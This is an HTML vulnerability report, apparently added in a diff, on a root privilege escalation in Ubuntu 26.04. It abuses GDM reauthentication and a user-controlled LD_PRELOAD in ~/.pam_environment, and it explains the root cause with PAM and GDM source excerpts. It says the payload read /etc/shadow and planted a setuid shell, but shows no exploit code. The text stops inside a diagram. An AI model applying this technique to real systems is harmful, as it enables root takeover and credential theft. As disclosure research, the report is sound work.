@@ -1,0 +1,868 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Root code execution GDM reauthentication and PAM environment</title>
+<meta name="author" content="Matko Zlatić (Hexxit)">
+<meta name="description" content="GDM runs the nested reauthentication worker as root with the graphical session&#x27;s PAM environment from pam_getenvlist(). Ubuntu&#x27;s GDM stacks enable pam_env user_readenv=1, so an unprivileged user can put LD_PRELOAD in ~/.pam_environment; after one ordinary login, any process of that user can open the reauthentication channel and have the loader execute attacker code as uid 0 before PAM authentication. Root was achieved with no sudo or pkexec.">
+<meta name="keywords" content="Ubuntu 26.04, security, privilege escalation, gdm3 50.1-0ubuntu0.1; Linux-PAM 1.7.0-5ubuntu3.2">
+<style>
+:root {
+  --paper: #fbf6ec;
+  --panel: #f8f0e2;
+  --panel-2: #f3e6d1;
+  --ink: #2d241c;
+  --ink-soft: #4a3a2b;
+  --muted: #756455;
+  --rule: #e3d3bd;
+  --rule-soft: #eddfcc;
+  --orange: #c2611f;
+  --orange-dark: #8a3f0f;
+  --orange-soft: #e8b47f;
+  --red: #a51f1f;
+  --olive: #5c6b2f;
+}
+
+@page {
+  size: A4;
+  margin: 16mm 15mm 17mm 15mm;
+  background: #fbf6ec;
+}
+
+
+html { color: var(--ink); background: var(--paper); }
+
+body {
+  margin: 0;
+  font-family: Carlito, "DejaVu Sans", sans-serif;
+  font-size: 10pt;
+  line-height: 1.46;
+  color: var(--ink);
+  background: var(--paper);
+  counter-reset: section;
+  hyphens: manual;
+}
+
+.page { max-width: 900px; margin: 0 auto; padding: 0; }
+
+@media screen {
+  html { background: #e9dcc8; }
+  body { padding: 28px 14px 44px; background: #e9dcc8; }
+  .page {
+    background: var(--paper);
+    border: 1px solid var(--rule);
+    box-shadow: 0 1px 0 #dcc8ac, 0 22px 55px rgba(72, 44, 17, 0.16);
+    padding: 34px 42px 46px;
+  }
+}
+
+@media print {
+  html, body { background: var(--paper); padding: 0; }
+  .page { max-width: none; padding: 0; }
+}
+
+.doc-head {
+  border-top: 4px solid var(--orange);
+  padding-top: 10px;
+  margin: 0 0 16px;
+}
+.doc-head.sev-critical { border-top-color: var(--red); }
+.doc-head.sev-high { border-top-color: var(--orange); }
+.doc-head.sev-medium { border-top-color: var(--orange-soft); }
+.doc-head.sev-low, .doc-head.sev-info { border-top-color: #b9a68f; }
+
+.kicker {
+  font-size: 7.6pt;
+  font-weight: 700;
+  letter-spacing: 0.14em;
+  text-transform: uppercase;
+  color: var(--orange-dark);
+  margin-bottom: 6px;
+}
+.kicker-rule {
+  display: inline-block;
+  width: 16px;
+  height: 3px;
+  background: var(--orange);
+  margin-right: 7px;
+  vertical-align: 2px;
+}
+.kicker .sep { color: var(--orange-soft); padding: 0 2px; }
+
+.title-table { width: 100%; border-collapse: collapse; margin: 0; }
+.title-table td { border: 0; padding: 0; vertical-align: top; }
+.title-table .idcell { width: 100px; text-align: right; padding-top: 6px; }
+
+h1 {
+  font-family: Carlito, "DejaVu Sans", sans-serif;
+  font-size: 22.5pt;
+  line-height: 1.14;
+  font-weight: 700;
+  letter-spacing: -0.012em;
+  margin: 0 0 2px;
+  color: #241a12;
+}
+h1 .cve { font-size: 10pt; color: var(--muted); font-weight: 400; white-space: nowrap; }
+
+.idchip {
+  display: inline-block;
+  background: var(--red);
+  color: #fff8ef;
+  font-size: 9pt;
+  font-weight: 700;
+  letter-spacing: 0.05em;
+  padding: 4px 9px 3px;
+  border-radius: 2px;
+  white-space: nowrap;
+}
+
+.lead {
+  font-size: 10.6pt;
+  line-height: 1.5;
+  color: var(--ink-soft);
+  margin: 7px 0 12px;
+}
+
+table.meta {
+  width: 100%;
+  border-collapse: collapse;
+  margin: 0 0 8px;
+  font-size: 8.5pt;
+  table-layout: fixed;
+}
+table.meta th, table.meta td {
+  padding: 3.5px 6px;
+  border-top: 1px solid var(--rule-soft);
+  vertical-align: top;
+}
+table.meta tr:last-child th, table.meta tr:last-child td { border-bottom: 1px solid var(--rule-soft); }
+table.meta th {
+  width: 13%;
+  text-align: left;
+  color: var(--muted);
+  font-weight: 700;
+  font-size: 7.3pt;
+  letter-spacing: 0.06em;
+  text-transform: uppercase;
+  background: #f5ead8;
+}
+table.meta td { width: 37%; color: var(--ink-soft); }
+
+.badge {
+  display: inline-block;
+  font-size: 8pt;
+  font-weight: 700;
+  padding: 1px 6px;
+  border: 1px solid;
+  border-radius: 2px;
+  line-height: 1.5;
+}
+.badge-verified { color: var(--orange-dark); background: #f8e2c8; border-color: var(--orange-soft); }
+.badge-negative { color: #5c5044; background: #eee7db; border-color: #cfc0aa; }
+.badge-partial { color: #7a4a12; background: #f5e4c7; border-color: #dfb276; }
+.badge-auth { color: var(--red); background: #f6dede; border-color: #d9a1a1; }
+.badge-info { color: #5c5044; background: #eee7db; border-color: #cfc0aa; }
+
+.sev {
+  display: inline-block;
+  font-size: 8pt;
+  font-weight: 700;
+  padding: 1px 7px;
+  border-radius: 2px;
+  line-height: 1.5;
+}
+.sevtag-critical { background: var(--red); color: #fff8ef; }
+.sevtag-high { background: var(--orange); color: #fff8ef; }
+.sevtag-medium { background: var(--orange-soft); color: #3a2412; }
+.sevtag-low { background: #efe2cf; color: #6b4a2f; border: 1px solid #d8c2a4; }
+.sevtag-info { background: #efe9df; color: #6b5c4d; border: 1px solid #d8ccbc; }
+
+.evidence {
+  font-size: 7.7pt;
+  color: var(--muted);
+  margin: 6px 0 0;
+  padding-top: 5px;
+  border-top: 1px solid var(--rule-soft);
+  line-height: 1.4;
+}
+.evidence .lbl {
+  text-transform: uppercase;
+  letter-spacing: 0.08em;
+  font-weight: 700;
+  color: var(--orange-dark);
+  font-size: 7pt;
+  margin-right: 4px;
+}
+
+h2 {
+  counter-increment: section;
+  font-family: Carlito, "DejaVu Sans", sans-serif;
+  font-size: 13.3pt;
+  font-weight: 700;
+  color: #35271b;
+  margin: 17px 0 7px;
+  padding: 8px 0 0;
+  border-top: 1px solid var(--rule);
+  break-after: avoid;
+  line-height: 1.22;
+}
+h2::before {
+  content: counter(section) ". ";
+  color: var(--orange);
+  font-weight: 700;
+}
+h3 {
+  font-size: 10.6pt;
+  font-weight: 700;
+  color: var(--orange-dark);
+  margin: 11px 0 4px;
+  break-after: avoid;
+}
+h4 {
+  font-size: 10pt;
+  font-weight: 700;
+  color: var(--ink-soft);
+  margin: 9px 0 3px;
+  break-after: avoid;
+}
+
+p { margin: 0 0 6.5px; }
+ul, ol { margin: 4px 0 8px; padding-left: 18px; }
+li { margin: 0 0 3px; }
+li > p { margin-bottom: 3px; }
+strong { color: #241a12; }
+em { color: var(--ink-soft); }
+code {
+  font-family: "DejaVu Sans Mono", monospace;
+  font-size: 0.86em;
+  background: #f1e4d1;
+  color: #7a3e00;
+  padding: 0 2px;
+  border-radius: 2px;
+  overflow-wrap: anywhere;
+}
+a { color: var(--orange-dark); text-decoration: none; border-bottom: 1px solid #ddb98f; }
+
+blockquote {
+  margin: 9px 0 10px;
+  padding: 7px 11px;
+  background: #f8edda;
+  border-left: 3px solid var(--orange);
+  color: var(--ink-soft);
+  break-inside: avoid;
+}
+blockquote p { margin: 0 0 4px; }
+blockquote p:last-child { margin-bottom: 0; }
+
+hr { border: 0; border-top: 1px solid var(--rule); margin: 14px 0; }
+
+table {
+  width: 100%;
+  border-collapse: collapse;
+  margin: 8px 0 11px;
+  font-size: 8.6pt;
+  line-height: 1.38;
+  table-layout: fixed;
+}
+th, td {
+  padding: 4px 6px;
+  border-bottom: 1px solid var(--rule-soft);
+  vertical-align: top;
+  text-align: left;
+  overflow-wrap: anywhere;
+}
+th {
+  background: #f3e6d1;
+  color: #4a3524;
+  font-weight: 700;
+  border-bottom: 1.4px solid var(--orange-soft);
+}
+tr { break-inside: avoid; }
+tbody tr:nth-child(even) td { background: #fdf9f1; }
+table code { font-size: 0.9em; }
+
+.codeblock {
+  margin: 8px 0 10px;
+  border: 1px solid #e2d2ba;
+  border-left: 3px solid var(--orange);
+  background: #f8f0e2;
+  break-inside: auto;
+}
+.code-head {
+  font-family: Carlito, "DejaVu Sans", sans-serif;
+  font-size: 7.4pt;
+  line-height: 1.3;
+  padding: 3px 8px;
+  background: #f1e2cc;
+  border-bottom: 1px solid #e4d2b8;
+  color: #6b5340;
+  letter-spacing: 0.04em;
+  text-transform: uppercase;
+}
+.code-title { font-weight: 700; color: #5c4028; }
+.code-lang { float: right; color: #9a7d5e; text-transform: lowercase; letter-spacing: 0.02em; }
+.codeblock pre {
+  margin: 0;
+  padding: 7px 9px;
+  font-family: "DejaVu Sans Mono", monospace;
+  font-size: 7.8pt;
+  line-height: 1.43;
+  white-space: pre-wrap;
+  overflow-wrap: anywhere;
+  tab-size: 4;
+  color: #2d241c;
+  background: transparent;
+}
+.codeblock code { background: none; padding: 0; color: inherit; font-size: inherit; }
+.codeblock .hll { background: #f3dfc2; }
+
+/* ---------- graphs ---------- */
+figure.graph {
+  margin: 10px 0 12px;
+  padding: 9px 10px 7px;
+  border: 1px solid var(--rule);
+  background: #fdf8ef;
+  break-inside: avoid;
+}
+.graph-body { text-align: center; margin: 0; }
+figure.graph svg { max-width: 100%; height: auto; }
+figure.graph figcaption {
+  margin-top: 5px;
+  font-size: 8pt;
+  line-height: 1.38;
+  color: var(--muted);
+  border-top: 1px solid var(--rule-soft);
+  padding-top: 4px;
+}
+.figlabel { color: var(--orange-dark); font-weight: 700; }
+
+.pagebreak { break-after: page; }
+
+.doc-foot {
+  margin-top: 16px;
+  padding-top: 6px;
+  border-top: 1px solid var(--rule);
+  font-size: 7.4pt;
+  color: #94816c;
+  display: flex;
+  justify-content: space-between;
+}
+.doc-foot span + span { text-align: right; }
+
+pre { line-height: 125%; }
+td.linenos .normal { color: inherit; background-color: transparent; padding-left: 5px; padding-right: 5px; }
+span.linenos { color: inherit; background-color: transparent; padding-left: 5px; padding-right: 5px; }
+td.linenos .special { color: #000000; background-color: #ffffc0; padding-left: 5px; padding-right: 5px; }
+span.linenos.special { color: #000000; background-color: #ffffc0; padding-left: 5px; padding-right: 5px; }
+.codeblock .hll { background-color: #ffffcc }
+.codeblock { background: #f8f0e2; color: #2D241C }
+.codeblock .c { color: #8A7A63; font-style: italic } /* Comment */
+.codeblock .err { color: #A51F1F; border: 1px solid #A51F1F } /* Error */
+.codeblock .k { color: #A63D12; font-weight: bold } /* Keyword */
+.codeblock .l { color: #5C6B2F } /* Literal */
+.codeblock .n { color: #3A2C20 } /* Name */
+.codeblock .o { color: #7A3E00 } /* Operator */
+.codeblock .p { color: #6B5A48 } /* Punctuation */
+.codeblock .ch { color: #8A7A63; font-style: italic } /* Comment.Hashbang */
+.codeblock .cm { color: #8A7A63; font-style: italic } /* Comment.Multiline */
+.codeblock .cp { color: #8A4B08; font-style: italic } /* Comment.Preproc */
+.codeblock .cpf { color: #8A7A63; font-style: italic } /* Comment.PreprocFile */
+.codeblock .c1 { color: #8A7A63; font-style: italic } /* Comment.Single */
+.codeblock .cs { color: #8A7A63; font-style: italic } /* Comment.Special */
+.codeblock .gd { color: #A51F1F } /* Generic.Deleted */
+.codeblock .gh { color: #8A4B08; font-weight: bold } /* Generic.Heading */
+.codeblock .gi { color: #5C6B2F } /* Generic.Inserted */
+.codeblock .gu { color: #8A4B08; font-weight: bold } /* Generic.Subheading */
+.codeblock .kc { color: #8A4B08; font-weight: bold } /* Keyword.Constant */
+.codeblock .kd { color: #A63D12; font-weight: bold } /* Keyword.Declaration */
+.codeblock .kn { color: #A63D12; font-weight: bold } /* Keyword.Namespace */
+.codeblock .kp { color: #A63D12; font-weight: bold } /* Keyword.Pseudo */
+.codeblock .kr { color: #A63D12; font-weight: bold } /* Keyword.Reserved */
+.codeblock .kt { color: #8A4B08; font-weight: bold } /* Keyword.Type */
+.codeblock .ld { color: #5C6B2F } /* Literal.Date */
+.codeblock .m { color: #A51F1F } /* Literal.Number */
+.codeblock .s { color: #5C6B2F } /* Literal.String */
+.codeblock .na { color: #8A4B08 } /* Name.Attribute */
+.codeblock .nb { color: #A63D12 } /* Name.Builtin */
+.codeblock .nc { color: #8A4B08 } /* Name.Class */
+.codeblock .no { color: #A51F1F } /* Name.Constant */
+.codeblock .nd { color: #3A2C20 } /* Name.Decorator */
+.codeblock .ni { color: #3A2C20 } /* Name.Entity */
+.codeblock .ne { color: #3A2C20 } /* Name.Exception */
+.codeblock .nf { color: #8A4B08 } /* Name.Function */
+.codeblock .nl { color: #3A2C20 } /* Name.Label */
+.codeblock .nn { color: #8A4B08 } /* Name.Namespace */
+.codeblock .nx { color: #3A2C20 } /* Name.Other */
+.codeblock .py { color: #3A2C20 } /* Name.Property */
+.codeblock .nt { color: #A63D12 } /* Name.Tag */
+.codeblock .nv { color: #6B4A2F } /* Name.Variable */
+.codeblock .ow { color: #A63D12; font-weight: bold } /* Operator.Word */
+.codeblock .pm { color: #6B5A48 } /* Punctuation.Marker */
+.codeblock .w { color: #2D241C } /* Text.Whitespace */
+.codeblock .mb { color: #A51F1F } /* Literal.Number.Bin */
+.codeblock .mf { color: #A51F1F } /* Literal.Number.Float */
+.codeblock .mh { color: #A51F1F } /* Literal.Number.Hex */
+.codeblock .mi { color: #A51F1F } /* Literal.Number.Integer */
+.codeblock .mo { color: #A51F1F } /* Literal.Number.Oct */
+.codeblock .sa { color: #5C6B2F } /* Literal.String.Affix */
+.codeblock .sb { color: #5C6B2F } /* Literal.String.Backtick */
+.codeblock .sc { color: #5C6B2F } /* Literal.String.Char */
+.codeblock .dl { color: #5C6B2F } /* Literal.String.Delimiter */
+.codeblock .sd { color: #6B7A3A; font-style: italic } /* Literal.String.Doc */
+.codeblock .s2 { color: #5C6B2F } /* Literal.String.Double */
+.codeblock .se { color: #A63D12 } /* Literal.String.Escape */
+.codeblock .sh { color: #5C6B2F } /* Literal.String.Heredoc */
+.codeblock .si { color: #5C6B2F } /* Literal.String.Interpol */
+.codeblock .sx { color: #5C6B2F } /* Literal.String.Other */
+.codeblock .sr { color: #5C6B2F } /* Literal.String.Regex */
+.codeblock .s1 { color: #5C6B2F } /* Literal.String.Single */
+.codeblock .ss { color: #5C6B2F } /* Literal.String.Symbol */
+.codeblock .bp { color: #A63D12 } /* Name.Builtin.Pseudo */
+.codeblock .fm { color: #8A4B08 } /* Name.Function.Magic */
+.codeblock .vc { color: #6B4A2F } /* Name.Variable.Class */
+.codeblock .vg { color: #6B4A2F } /* Name.Variable.Global */
+.codeblock .vi { color: #6B4A2F } /* Name.Variable.Instance */
+.codeblock .vm { color: #6B4A2F } /* Name.Variable.Magic */
+.codeblock .il { color: #A51F1F } /* Literal.Number.Integer.Long */
+@page {
+  size: A4;
+  margin: 16mm 15mm 17mm 15mm;
+  background: #fbf6ec;
+  @bottom-left {
+    content: "GDM-1 · Ubuntu 26.04 security research";
+    font-family: Carlito, "DejaVu Sans", sans-serif;
+    font-size: 7.2pt;
+    color: #94816c;
+    padding-top: 3mm;
+    border-top: 0.5pt solid #ddcbb3;
+    width: 70%;
+  }
+  @bottom-right {
+    content: "Page " counter(page) " of " counter(pages);
+    font-family: Carlito, "DejaVu Sans", sans-serif;
+    font-size: 7.2pt;
+    color: #94816c;
+    padding-top: 3mm;
+    border-top: 0.5pt solid #ddcbb3;
+    text-align: right;
+    width: 30%;
+  }
+}
+</style>
+</head>
+<body>
+<main class="page">
+<header class="doc-head sev-critical">
+  <div class="kicker"><span class="kicker-rule"></span> Security report <span class="sep">·</span> Ubuntu 26.04 LTS</div>
+  <table class="title-table"><tr>
+    <td><h1>Root code execution via GDM reauthentication and PAM environment</h1></td>
+  </tr></table>
+  <p class="lead">An unprivileged user can put LD_PRELOAD in ~/.pam_environment and after one ordinary login, any process of that user can trigger and execute attacker code as root.</p>
+  <table class="meta"><tr><th>Affected</th><td>Ubuntu 26.04.1 LTS, kernel 7.0.0-42-generic</td><th>Access</th><td>Unauthenticated local user; one subsequent GDM login</td></tr>
+  <tr><th>Class</th><td><strong>Local privilege escalation (root code exec)</strong></td><th>Component</th><td>gdm3 50.1-0ubuntu0.1; Linux-PAM 1.7.0-5ubuntu3.2</td></tr>
+<tr><th>Severity</th><td><span class="sev sevtag-critical">Critical</span></td><th>Status</th><td><span class="badge badge-verified">Verified on target</span></td></tr></table>
+</header>
+<h2 id="summary">Summary</h2>
+<p>GDM's reauthentication service is meant to re-check the password of the user who owns a running graphical session. For a normal, non-frozen session it creates a nested <code>gdm-session-worker</code> <strong>as root</strong> and gives it a copy of the outer session worker's PAM environment, returned by <code>pam_getenvlist()</code>. On Ubuntu that environment can contain variables read from the user's own <code>~/.pam_environment</code>, because every GDM PAM stack enables <code>pam_env.so user_readenv=1</code>.</p>
+<p>An unprivileged user therefore writes <code>LD_PRELOAD</code> into <code>~/.pam_environment</code>, logs in normally once, and later calls <code>Manager.OpenReauthenticationChannel</code> followed by <code>UserVerifier.BeginVerificationForUser</code>. The root worker is <code>exec</code>'d with the poisoned environment before any PAM authentication; <code>/usr/libexec/gdm-session-worker</code> is not setuid, so <code>AT_SECURE</code> is false and <code>ld.so</code> honors the preload. The captured payload runs as <code>euid=0 uid=0</code>, copies <code>/etc/shadow</code>, and installs a setuid-root shell.</p>
+<h2 id="background-and-concepts">Background concepts</h2>
+<p><strong>PAM</strong> (Pluggable Authentication Modules) is the layer between a login program and the system's authentication policy. A <em>service</em> such as <code>gdm-password</code> names a stack of modules in <code>/etc/pam.d/</code>. The stack has phases: <code>auth</code> checks credentials, <code>account</code> checks expiry, <code>session</code> sets up the session, and <code>password</code> changes secrets. Modules can store key/value pairs in a per-login <em>PAM handle</em>; <code>pam_getenvlist()</code> returns that handle's environment as a <code>NULL</code>-terminated array of <code>NAME=value</code> strings.</p>
+<p><strong>GDM</strong> is the GNOME display manager. It runs as root, draws the greeter, and starts a per-user <code>gdm-session-worker</code> (the "outer worker") when someone logs in. That worker runs the PAM stack for the chosen service and keeps the PAM handle for the lifetime of the session, because later operations (unlock, reauthentication) need it.</p>
+<p><strong>Reauthentication</strong> is how a running desktop asks GDM to verify the user again, for example before an administrative action or when unlocking. A local process calls <code>org.gnome.DisplayManager.Manager.OpenReauthenticationChannel</code> on the system bus. GDM resolves the caller's logind session, asks the outer worker to start a reauthentication, and returns the address of a private Unix socket. The caller connects to that socket and speaks the <code>org.gnome.DisplayManager.UserVerifier</code> interface. The socket is created mode 0666 in a 0711 directory, but the server checks the connecting uid during the D-Bus handshake, so only a process of the session user can use the returned channel. The outer worker creates a nested <code>GdmSession</code> in <code>REAUTHENTICATE</code> mode, which spawns a second, nested <code>gdm-session-worker</code> to run the selected PAM service. Reauthentication never opens a new login session or starts the user's session program; it only reports success or failure.</p>
+<p><strong>The loader hook.</strong> When Linux starts a dynamically linked program, <code>ld.so</code> reads <code>LD_PRELOAD</code> from the environment and maps the named shared objects before the program's own code. Their constructors run first. For setuid/setgid programs the kernel sets the <code>AT_SECURE</code> auxiliary vector and the loader ignores <code>LD_PRELOAD</code>, because the caller must not choose code in a privileged process. The nested GDM worker is not setuid: it is an ordinary <code>0755 root:root</code> binary that inherits root from its parent, so <code>AT_SECURE</code> is false.</p>
+<p>The trust boundary is therefore: a file the user owns (<code>~/.pam_environment</code>) is read by a root login worker, its contents are copied into the environment of a second root process, and the dynamic loader treats one of those values as a path to code. Nothing checks that the variable is safe for a privileged <code>exec</code>.</p>
+<h2 id="affected-component-and-root-cause">Root cause</h2>
+<h3 id="the-session-stack-reads-a-user-owned-file">The session stack reads a user-owned file</h3>
+<p>All three GDM login services use the same <code>pam_env</code> session line. This excerpt is from the installed package sources; unrelated lines are omitted:</p>
+<div class="codeblock"><div class="code-head"><span class="code-lang">text</span><span class="code-title">Ubuntu GDM PAM stacks (excerpt)</span></div><pre><code class="language-text"># /etc/pam.d/gdm-password
+session required        pam_env.so readenv=1
+session required        pam_env.so readenv=1 user_readenv=1 envfile=/etc/default/locale
+
+# /etc/pam.d/gdm-autologin
+session required        pam_env.so readenv=1
+session required        pam_env.so readenv=1 user_readenv=1 envfile=/etc/default/locale
+
+# /etc/pam.d/gdm-launch-environment
+session required        pam_env.so readenv=1
+session required        pam_env.so readenv=1 user_readenv=1 envfile=/etc/default/locale
+</code></pre></div>
+<p><code>user_readenv=1</code> tells <code>pam_env</code> to read <code>$HOME/.pam_environment</code> for the PAM user. The module drops privileges only while reading the file, then hands every parsed entry to <code>pam_putenv()</code>:</p>
+<div class="codeblock"><div class="code-head"><span class="code-lang">c</span><span class="code-title">Linux-PAM 1.7.0 modules/pam_env/pam_env.c (excerpt)</span></div><pre><code class="language-c"><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">pam_modutil_drop_priv</span><span class="p">(</span><span class="n">pamh</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">privs</span><span class="p">,</span><span class="w"> </span><span class="n">user_entry</span><span class="p">))</span><span class="w"> </span><span class="p">{</span>
+<span class="w">  </span><span class="n">retval</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">PAM_SESSION_ERR</span><span class="p">;</span>
+<span class="p">}</span><span class="w"> </span><span class="k">else</span><span class="w"> </span><span class="p">{</span>
+<span class="w">  </span><span class="n">retval</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">_parse_config_file</span><span class="p">(</span><span class="n">pamh</span><span class="p">,</span><span class="w"> </span><span class="n">ctrl</span><span class="p">,</span><span class="w"> </span><span class="n">envpath</span><span class="p">);</span>
+<span class="w">  </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">pam_modutil_regain_priv</span><span class="p">(</span><span class="n">pamh</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">privs</span><span class="p">))</span>
+<span class="w">    </span><span class="n">retval</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">PAM_SESSION_ERR</span><span class="p">;</span>
+<span class="p">}</span>
+<span class="p">...</span>
+<span class="cm">/* set the env var, if it fails, we break out of the loop */</span>
+<span class="n">retval</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">pam_putenv</span><span class="p">(</span><span class="n">pamh</span><span class="p">,</span><span class="w"> </span><span class="n">key</span><span class="p">);</span>
+</code></pre></div>
+<p>There is no name filter in that loop. The key check accepts alphanumerics and underscore, so <code>LD_PRELOAD</code> is a valid key, and the value is copied verbatim.</p>
+<h3 id="the-outer-worker-keeps-the-environment">The outer worker keeps the environment</h3>
+<p>When the reauthentication request arrives, the outer worker passes its PAM environment into the nested session:</p>
+<div class="codeblock"><div class="code-head"><span class="code-lang">c</span><span class="code-title">gdm3 daemon/gdm-session-worker.c (excerpt)</span></div><pre><code class="language-c"><span class="k">static</span><span class="w"> </span><span class="k">const</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">const</span><span class="w"> </span><span class="o">*</span>
+<span class="n">gdm_session_worker_get_environment</span><span class="w"> </span><span class="p">(</span><span class="n">GdmSessionWorker</span><span class="w"> </span><span class="o">*</span><span class="n">worker</span><span class="p">)</span>
+<span class="p">{</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="p">(</span><span class="k">const</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">const</span><span class="w"> </span><span class="o">*</span><span class="p">)</span><span class="w"> </span><span class="n">pam_getenvlist</span><span class="w"> </span><span class="p">(</span><span class="n">worker</span><span class="o">-&gt;</span><span class="n">pam_handle</span><span class="p">);</span>
+<span class="p">}</span>
+<span class="p">...</span>
+<span class="n">environment</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">gdm_session_worker_get_environment</span><span class="w"> </span><span class="p">(</span><span class="n">worker</span><span class="p">);</span>
+<span class="n">request</span><span class="o">-&gt;</span><span class="n">session</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">gdm_session_new</span><span class="w"> </span><span class="p">(</span><span class="n">GDM_SESSION_VERIFICATION_MODE_REAUTHENTICATE</span><span class="p">,</span>
+<span class="w">                                    </span><span class="n">uid_of_caller</span><span class="p">,</span>
+<span class="w">                                    </span><span class="n">worker</span><span class="o">-&gt;</span><span class="n">hostname</span><span class="p">,</span>
+<span class="w">                                    </span><span class="n">worker</span><span class="o">-&gt;</span><span class="n">display_device</span><span class="p">,</span>
+<span class="w">                                    </span><span class="n">worker</span><span class="o">-&gt;</span><span class="n">display_seat_id</span><span class="p">,</span>
+<span class="w">                                    </span><span class="n">worker</span><span class="o">-&gt;</span><span class="n">display_is_local</span><span class="p">,</span>
+<span class="w">                                    </span><span class="n">environment</span><span class="p">);</span>
+</code></pre></div>
+<p><code>gdm_session_new()</code> stores the array as <code>conversation-environment</code>; <code>set_conversation_environment()</code> copies it with <code>g_strdupv()</code>. No key is removed and no value is checked.</p>
+<h3 id="the-nested-worker-is-spawned-with-it">The nested worker is spawned with it</h3>
+<p>When the user starts a conversation on the returned socket, <code>start_conversation()</code> attaches that environment to a new <code>GdmSessionWorkerJob</code>, and the job passes it straight to <code>g_spawn_async_with_pipes()</code>:</p>
+<div class="codeblock"><div class="code-head"><span class="code-lang">c</span><span class="code-title">gdm3 daemon/gdm-session.c and gdm-session-worker-job.c (excerpt)</span></div><pre><code class="language-c"><span class="n">conversation</span><span class="o">-&gt;</span><span class="n">job</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">gdm_session_worker_job_new</span><span class="w"> </span><span class="p">();</span>
+<span class="n">gdm_session_worker_job_set_for_reauth</span><span class="w"> </span><span class="p">(</span><span class="n">conversation</span><span class="o">-&gt;</span><span class="n">job</span><span class="p">,</span>
+<span class="w">        </span><span class="n">self</span><span class="o">-&gt;</span><span class="n">verification_mode</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">GDM_SESSION_VERIFICATION_MODE_REAUTHENTICATE</span><span class="p">);</span>
+<span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">self</span><span class="o">-&gt;</span><span class="n">conversation_environment</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="nb">NULL</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">gdm_session_worker_job_set_environment</span><span class="w"> </span><span class="p">(</span><span class="n">conversation</span><span class="o">-&gt;</span><span class="n">job</span><span class="p">,</span>
+<span class="w">                </span><span class="p">(</span><span class="k">const</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">const</span><span class="w"> </span><span class="o">*</span><span class="p">)</span><span class="w"> </span><span class="n">self</span><span class="o">-&gt;</span><span class="n">conversation_environment</span><span class="p">);</span>
+<span class="p">}</span>
+<span class="p">...</span>
+<span class="n">ret</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">g_spawn_async_with_pipes</span><span class="w"> </span><span class="p">(</span><span class="nb">NULL</span><span class="p">,</span>
+<span class="w">                                </span><span class="p">(</span><span class="kt">char</span><span class="w"> </span><span class="o">**</span><span class="p">)</span><span class="w"> </span><span class="n">args</span><span class="o">-&gt;</span><span class="n">pdata</span><span class="p">,</span>
+<span class="w">                                </span><span class="p">(</span><span class="kt">char</span><span class="w"> </span><span class="o">**</span><span class="p">)</span><span class="n">env</span><span class="o">-&gt;</span><span class="n">pdata</span><span class="p">,</span>
+<span class="w">                                </span><span class="n">G_SPAWN_SEARCH_PATH</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">G_SPAWN_DO_NOT_REAP_CHILD</span>
+<span class="w">                                </span><span class="o">|</span><span class="w"> </span><span class="n">G_SPAWN_FILE_AND_ARGV_ZERO</span><span class="p">,</span>
+<span class="w">                                </span><span class="p">...</span>
+</code></pre></div>
+<p>Both the outer worker and the captured nested worker show <code>Uid: 0 0 0 0</code>; the nested worker's parent is the outer <code>gdm-session-worker</code>. <code>g_spawn</code> does not change credentials, so the new <code>/usr/libexec/gdm-session-worker</code> starts with euid 0. Its argv is <code>gdm-session-worker [pam/&lt;service&gt;]</code>; <code>GDM_SESSION_FOR_REAUTH=1</code> is added to the environment, but the attacker's entries are left in place. Because the binary is <code>0755 root:root</code> and not setuid, the kernel does not set <code>AT_SECURE</code>, and the loader preloads the attacker library. The constructor runs before <code>main()</code> calls <code>pam_start()</code>, so the payload executes before any password is requested or checked.</p>
+<p>The developers already implement the safe version for frozen sessions. In <code>open_temporary_reauthentication_channel()</code> the comment and code are explicit:</p>
+<div class="codeblock"><div class="code-head"><span class="code-lang">c</span><span class="code-title">gdm3 daemon/gdm-manager.c (excerpt)</span></div><pre><code class="language-c"><span class="cm">/* Note we&#39;re just using a minimal environment here rather than the</span>
+<span class="cm"> * session&#39;s environment because the caller is unprivileged and the</span>
+<span class="cm"> * associated worker will be privileged */</span>
+<span class="n">environment</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">g_get_environ</span><span class="w"> </span><span class="p">();</span>
+</code></pre></div>
+<p>The running-session path does not use that minimal environment. That difference is the root cause.</p>
+<figure class="graph"><div class="graph-body"><svg role="img" style="max-width:100%;height:auto" width="149pt" height="413pt"
+ viewBox="0.00 0.00 149.00 413.00" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
+<g id="graph0" class="graph" transform="scale(1 1) rotate(0) translate(8.64 404.64)">
+<title>env</title>
+<g id="node1" class="node">
+<title>a</title>
